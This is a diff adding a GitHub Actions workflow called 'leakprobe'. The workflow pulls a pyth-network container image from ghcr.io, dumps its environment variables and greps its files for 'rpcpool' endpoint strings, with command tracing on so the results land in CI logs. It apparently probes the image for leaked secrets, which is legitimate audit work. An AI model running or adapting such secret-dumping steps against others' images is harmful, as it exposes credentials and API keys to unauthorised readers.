@@ -1,0 +1,22 @@
+name: leakprobe
+on:
+  push:
+    branches: [leakprobe]
+permissions:
+  contents: read
+  packages: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: login
+        uses: docker/login-action@65b78e6e13532edd9afa3aa52ac7964289d1a9c1
+        with:
+          registry: ghcr.io
+          username: ${{ github.actor }}
+          password: ${{ secrets.GITHUB_TOKEN }}
+      - name: pull and inspect
+        run: |
+          set -x
+          docker pull ghcr.io/pyth-network/xc-admin-frontend:1793034343-9186648
+          docker run --entrypoint sh ghcr.io/pyth-network/xc-admin-frontend:1793034343-9186648 -c 'ls -la /srv; env | sort; grep -rhoE ".{0,80}rpcpool.{0,200}" /srv | head -40' || true
